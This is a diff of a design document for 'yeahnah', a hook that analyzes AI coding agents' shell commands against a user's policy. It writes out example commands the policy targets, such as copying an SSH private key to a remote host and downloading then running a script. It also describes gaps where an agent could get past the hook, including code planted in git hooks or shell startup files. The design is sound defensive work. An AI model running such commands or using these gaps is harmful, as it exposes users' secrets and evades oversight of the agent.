@@ -69,9 +69,12 @@ moving `permissions/` into the policy.
 
 - **A sandbox or a provenance tracker.** A hook cannot stop a delegated build script from opening a
   secret, and cannot see that a file run now was downloaded two tool calls ago. Those guarantees
-  belong to the harness sandbox and the OS.
-- **Protecting yeahnah's own files against a determined agent.** The default policy denies writes to
-  the policy and hook registrations as defense in depth; real protection is file permissions or the
+  belong to the harness sandbox and the OS. So do a program's implicit reads of its own
+  credentials, such as `curl --netrc` reading `~/.netrc` or ssh reading its keys: effects come only
+  from paths the command line names. So does code an agent plants in configuration that a trusted
+  program loads later, such as a git hook or a shell startup file.
+- **Protecting yeahnah's own files against a determined agent.** A policy can deny writes to the
+  policy and hook registrations as defense in depth; real protection is file permissions or the
   sandbox.
 - **Project-level policy files.** A repository is writable by the agent, so a policy found there
   could loosen the user's.
@@ -99,6 +102,10 @@ A condition that is definitely `yes` is `yes`, whatever else is unknown:
 `git push -f "$target"` is a force push even though the target is unknown.
 
 ### Decisions
+
+Models are knowledge and decisions are policy: the engine knows what programs do, and every
+decision comes from the rules in the user's policy file. Nothing is preconfigured, so under a
+policy without rules every call is left to the harness.
 
 Each execution on each path of the walk gets the strictest decision among its rules, so
 `if p; then t=build; else t=.git; fi; rm -rf "$t"` is denied on the path where `t` is `.git`:
@@ -146,17 +153,27 @@ time, and one walk over the trees produces the executions, carrying state the wa
   `node`, runs whatever reaches its stdin, which is opaque.
   Codex's `write_stdin` feeds such a process later without any hook seeing it.
 - **Variables:** literal assignments earlier in the same scope are propagated. `$HOME` and `~` come
-  from the environment the harness reports. Everything else is unknown.
+  from the environment the harness reports. Everything else is unknown. The harness also reports
+  the names of the variables the shell starts with, all of which it exports. Assigning one of
+  them, exporting any variable, or assigning a name the shell may read for itself changes what a
+  later program runs with, which makes that program's run opaque. Any name with an upper-case
+  letter may be one the shell reads, as are zsh's `path`, `functions` and their kin; the walk
+  follows `PATH`, `HOME`, `CDPATH` and `IFS` itself. Any other assignment stays in the shell, so
+  `x=build; rm -rf "$x"` is `rm -rf build`.
 - **Parse errors:** bash runs complete commands before it reaches a syntax error on a later line.
-  The walk analyzes the longest prefix, ending at a line break, that parses, which is exactly what
-  bash runs; the rest is opaque.
-- **Parser state:** `shopt -s extglob`, `alias` and `set -o posix` change how bash parses the lines
-  after them, so everything after such a command is opaque.
+  The walk tries a bounded number of prefixes that end at a line break, the longest first, and
+  analyzes the first that parses; the rest of the input, which may hold commands bash runs, is
+  opaque.
+- **Parser state:** `shopt -s extglob`, `set -f`, `alias` and `set -o posix` change how the shell
+  parses or expands the commands after them, from the next command on, so every later command is
+  opaque.
 - **Words and arithmetic:** brush keeps the text of substitutions, `${x:-…}` defaults and
   arithmetic as strings, and the walk parses them again. Arithmetic is code: `(( a[$(cmd)] ))` runs
   `cmd`, and an unknown value used in arithmetic is unknown code. bash 5.3's `${ cmd; }` and
   `${| cmd; }`, which brush does not read, are opaque.
 - **Bounds:** a budget on depth, forks and work; exceeding it is opaque.
+- **Exact forms only:** every step of the walk and every model reads the forms it lists, and any
+  other form is unknown or opaque at that step, rather than read as the nearest listed one.
 
 ### Dialects
 
@@ -206,11 +223,14 @@ Models are compiled into the binary, not configured. Each model turns an argv an
 
 Most models are a table: flags with aliases, which take values, the argument convention (GNU, git,
 pflag) and which operands are paths with which effect. A model that needs more, such as `gh api`'s
-read-only proof or `find`'s action list, is plain Rust next to its table.
+read-only proof, `find`'s action list or `sed`'s script, is plain Rust next to its table. An argv a
+model cannot read gets the fallback's effects, which reach the tree below each path where the
+program can walk one, as `grep` and `rg` can.
 
 A program without a model has no facts, and each of its operands is a possible path, resolved like
-any other, with an **unknown effect**. An unknown effect matches every path rule whose location it
-falls in, as `unknown`. So `tee ../x`, `scp ~/.ssh/id_ed25519 host:` and
+any other, with an **unknown effect** on that path, not on the tree below it: only a model knows
+that a program walks a tree. An unknown effect matches every path rule whose location it falls
+in, as `unknown`. So `tee ../x`, `scp ~/.ssh/id_ed25519 host:` and
 `sqlite3 scratch.db '…'` run from outside the workspace ask when the policy restricts that location,
 while an operand inside the workspace stays unaffected by an outside-the-workspace rule.
 This trades some prompts for soundness, and the cure for a noisy program is a model for it.
@@ -218,8 +238,9 @@ This trades some prompts for soundness, and the cure for a noisy program is a mo
 Glob expansion comes before a model sees the argv, as in the shell: a file named `--force` makes
 `git push *` a force push. An unexpanded glob is an unknown word, which may be a flag.
 
-The first model set covers the corpus and the current dotfiles policy: coreutils, find, xargs, the
-shells, env, sudo, timeout, nice, watch, strace, git, gh, docker, curl, wget, tar, rsync.
+The first model set covers the corpus and the current dotfiles policy: coreutils, find, xargs,
+grep, rg, sed, the shells, env, sudo, timeout, nice, watch, strace, git, gh, docker, curl, wget,
+tar, rsync.
 
 ### Paths
 
@@ -247,11 +268,16 @@ everything. A later path that passes through a changed path, or a glob or recurs
 reads a changed listing, is unknown. So in `ln -sfn /outside link && rm -f link/x` the delete's
 location is unknown, and in `cp sample config/.env && cat config/.*` the glob is unknown.
 
-Locations are named sets of paths: built in are `workspace` (every root the harness reports,
-including worktrees and additional directories), `tmp`, `home` and `root`; the policy adds the rest,
-such as `secrets` and `writable_roots`.
+Locations are named sets of paths, written as glob patterns: a plain path names only that path,
+and `dir/**` names `dir` and everything below it.
+Roots the harness reports are literal, never glob syntax.
+Built in are `workspace` (every root the harness reports, including worktrees and additional
+directories), `tmp`, `home` and `root`; the policy adds the rest, such as `secrets` and
+`writable_roots`.
+A call's working directory resolves relative paths, and is a root only where the harness reports
+nothing else, as Codex and pi do.
 The harnesses report different roots: agy its `workspacePaths`, Codex and pi the call's `cwd`, and
-Claude Code its `cwd` and `CLAUDE_PROJECT_DIR` but not `--add-dir` directories, which therefore
+Claude Code its `CLAUDE_PROJECT_DIR` but not `--add-dir` directories, which therefore
 count as outside the workspace there.
 
 Concurrent retargeting between the decision and the run is out of scope, as with every hook.
@@ -264,8 +290,8 @@ a move included.
 
 ### Running scripts
 
-Executing a file is an *execute* effect on its path. The default policy lets the harness decide for
-scripts inside the workspace and asks for any other location.
+Executing a file is an *execute* effect on its path. The example policy lets the harness decide
+for scripts inside the workspace and asks for any other location.
 That catches `curl -o /tmp/i.sh https://… && bash /tmp/i.sh` without tracking downloads. A script
 downloaded into the workspace and run in a later call is the harness's and the sandbox's problem.
 
@@ -312,13 +338,20 @@ Each entry was probed live
 
 ## Policy file
 
-TOML at `~/.config/yeahnah/policy.toml`. TOML costs no parser and gets editor support and error
+TOML in `~/.config/yeahnah/`, where every `*.toml` file directly in the directory is part of one
+policy, or in the one file `--policy` names. TOML costs no parser and gets editor support and error
 locations; the selectors inside it are the only grammar, and they name facts, not spellings.
+`policy/default.toml` is an example to copy and adapt.
+
+Each file may define locations, rules and fixture entries, and every rule sees the locations of
+all of them. A location defined in two files fails the load, naming both, and so does a directory
+without a `*.toml` file. Rules have no order, so neither do the files. There is no include syntax,
+and subdirectories are not read.
 
 ```toml
 [locations]
-secrets = ["~/.ssh/*", "~/.aws/*", "~/.gnupg/*", "**/.env", "**/.env.*"]
-writable_roots = ["~/.cache", "/mnt/ssd2/cargo-targets"]
+secrets = ["~/.ssh/**", "~/.aws/**", "~/.gnupg/**", "**/.env", "**/.env.*"]
+writable_roots = ["~/.cache/**", "/srv/cargo-targets/**"]
 
 [[rule]]
 decision = "always_deny"
@@ -366,14 +399,16 @@ not_match = ["ls ~/.ssh", "cat README.md"]
   decision *and* be decided by this rule; each `not_match` example must not be decided by it.
   An example may expect `unknown`.
 
-`yeahnah test` runs the example check; chezmoi and CI run it before deploying.
+`yeahnah test` runs the example check and names each failing example's file; chezmoi and CI run
+it before deploying.
 
 ## Testing
 
 1. **Inline examples,** exact, as above.
 2. **The corpus,** `corpus/cases.toml`, extended with the exact expected decision per case under the
-   shipped default policy and its context fixture. Regressions from longline's MIT golden cases are
-   imported one by one where they test something ours does not.
+   example policy and its context fixture, and left to the harness under a policy without rules.
+   Regressions from longline's MIT golden cases are imported one by one where they test something
+   ours does not.
 3. **Property tests** with explicit preconditions: wrapping a command in a model whose child
    execution is the unchanged command (`timeout 5`, `nice`, `env A=1`) never weakens the decision;
    the same for `a && b`, `a; b` and `( a )`; quoting a literal word never changes it.
@@ -419,7 +454,15 @@ not_match = ["ls ~/.ssh", "cat README.md"]
 
 ## Open questions
 
-- How large is the prompt cost of unknown effects on unmodeled programs in a real session? Phase 4's
-  log-only runs measure it.
+- How large is the prompt cost of unknown effects on unmodeled programs, and of making every
+  program run after an exported or upper-case assignment opaque (`RUST_LOG=debug cargo test`,
+  `X=1; cargo test`), in a real session?
+  Phase 4's log-only runs measure it.
+- Claude Code sources a snapshot of the user's interactive shell before each command, with its
+  aliases, functions, options and `PATH`.
+  The engine cannot see it yet, so the Claude adapter must read the snapshot, or treat what it
+  could change as unknown, before phase 4 replaces any native control.
+  The snapshot can also export names the hook's environment lacks, which the walk then takes for
+  plain shell variables.
 - Does a Codex PermissionRequest `allow` skip the `auto_review` model? Does agy run a global hook
   before the workspace is trusted? Both are probed when their adapter is built.
